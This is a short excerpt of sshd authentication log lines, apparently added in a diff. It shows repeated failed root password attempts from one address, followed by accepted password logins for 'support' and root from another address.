+Nov 24 02:31:22 web01 sshd[3362]: Failed password for root from 198.51.100.23 port 50011 ssh2
+Nov 24 02:31:25 web01 sshd[3385]: Failed password for root from 198.51.100.23 port 50012 ssh2
+Nov 24 02:31:26 web01 sshd[3396]: Failed password for root from 198.51.100.23 port 50013 ssh2
+Nov 24 02:31:28 web01 sshd[3422]: Failed password for root from 198.51.100.23 port 50014 ssh2
+Nov 24 02:31:31 web01 sshd[3433]: Connection closed by authenticating user root 198.51.100.23 port 50015 [preauth]
+Nov 24 03:16:29 web01 sshd[3794]: Accepted password for support from 203.0.113.66 port 41022 ssh2
+Nov 24 03:16:29 web01 sshd[3794]: pam_unix(sshd:session): session opened for user support(uid=1002) by support(uid=0)
+Nov 24 03:18:29 web01 sshd[3821]: Accepted password for root from 203.0.113.66 port 41090 ssh2
